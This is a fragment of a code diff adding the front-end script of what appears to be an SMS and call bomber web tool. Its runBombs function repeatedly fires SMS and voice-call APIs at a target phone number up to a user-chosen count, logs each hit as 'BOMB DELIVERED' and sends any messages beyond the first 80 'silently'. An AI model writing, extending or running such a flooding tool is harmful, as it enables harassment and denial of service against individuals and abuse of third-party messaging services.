+        const msgs = ['SENDING...','BOMBING...','FIRING...','TARGETING...','CALLING...'];
+        let i = 0;
+        overlayInterval = setInterval(() => {
+            document.getElementById('overlayTxt').textContent = msgs[++i % msgs.length];
+        }, 900);
+    } else {
+        overlay.classList.remove('active');
+        clearInterval(overlayInterval);
+    }
+}
+
+function addLogLine(num, apiId, msg, isVoice) {
+    const logLines = document.getElementById('logLines');
+    const bombLog = document.getElementById('bombLog');
+    const line = document.createElement('div');
+    line.className = 'log-line ' + (isVoice ? 'voice-line' : 'sms-line');
+    line.innerHTML =
+        '<span class="lnum">#' + String(num).padStart(3,'0') + '</span>' +
+        '<span class="lcheck">&#10003;</span>' +
+        '<span class="lsrc">' + apiId + '</span>' +
+        '<span>' + msg + '</span>';
+    logLines.appendChild(line);
+    bombLog.scrollTop = bombLog.scrollHeight;
+}
+
+async function runBombs(phone, amount) {
+    const bombLog = document.getElementById('bombLog');
+    const logLines = document.getElementById('logLines');
+    const logDone = document.getElementById('logDone');
+    const progBar = document.getElementById('progBar');
+    const sSent = document.getElementById('sSent');
+    const sStatus = document.getElementById('sStatus');
+    const logHeader = document.getElementById('logHeader');
+
+    bombLog.style.display = 'block';
+    logLines.innerHTML = '';
+    logDone.style.opacity = '0';
+    progBar.style.width = '0%';
+    logHeader.textContent = 'BOMB LOG — TARGET: +' + phone;
+
+    const allApis = [...SMS_APIS, VOICE_API];
+    const showMax = Math.min(amount, 80);
+    const delay = amount <= 20 ? 200 : amount <= 50 ? 120 : amount <= 100 ? 70 : amount <= 300 ? 40 : 18;
+
+    for (let i = 1; i <= showMax; i++) {
+        const api = allApis[(i - 1) % allApis.length];
+        const isVoice = api.id === 'MOCASA';
+        api.fn(phone).then(() => {
+            setPill(api.id, 'active', isVoice);
+        }).catch(() => {
+            setPill(api.id, 'fail', isVoice);
+        });
+
+        addLogLine(i, api.id, isVoice ? 'VOICE CALL SENT to +' + phone : 'BOMB DELIVERED to +' + phone, isVoice);
+        sSent.textContent = i;
+        progBar.style.width = Math.round((i / amount) * 100) + '%';
+        await sleep(delay);
+    }
+
+    if (amount > 80) {
+        const extra = document.createElement('div');
+        extra.className = 'log-line sms-line';
+        extra.style.color = 'var(--text-sub)';
+        extra.innerHTML = '<span class="lnum">...</span><span class="lcheck">+</span><span>' + (amount - 80) + ' more delivered silently</span>';
+        logLines.appendChild(extra);
+        document.getElementById('bombLog').scrollTop = document.getElementById('bombLog').scrollHeight;
+        sSent.textContent = amount;
+
+        const remaining = amount - 80;
+        const batchSize = 10;
+        for (let i = 0; i < remaining; i++) {
+            const api = allApis[(80 + i) % allApis.length];
+            api.fn(phone);
+            if (i % batchSize === 0) await sleep(30);
+        }
+    }
+
+    progBar.style.width = '100%';
+    logDone.style.opacity = '1';
+    sStatus.textContent = 'OK';
+}
+
+document.getElementById('mainForm').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const phone = formatPhone(document.getElementById('phone').value.trim());
+    const amount = parseInt(document.getElementById('amount').value) || 0;
+
+    if (!phone || phone.length < 9) { showError('Enter a valid phone number.'); return; }
+    if (!amount || amount < 1) { showError('Enter a valid SMS count.'); return; }
+
+    document.getElementById('statusBox').style.display = 'none';
+    document.getElementById('bombLog').style.display = 'none';
+    resetStats();
+    document.getElementById('sTarget').textContent = amount;
+    document.getElementById('sStatus').textContent = '...';
+    SMS_APIS.forEach(a => setPill(a.id, '', false));
+    setPill('MOCASA', '', true);
+
+    setLoading(true);
+    await sleep(300);
+    setLoading(false);
+    await runBombs(phone, amount);
+});
+
+buildApiGrid();
 </script>
 </body>
 </html>
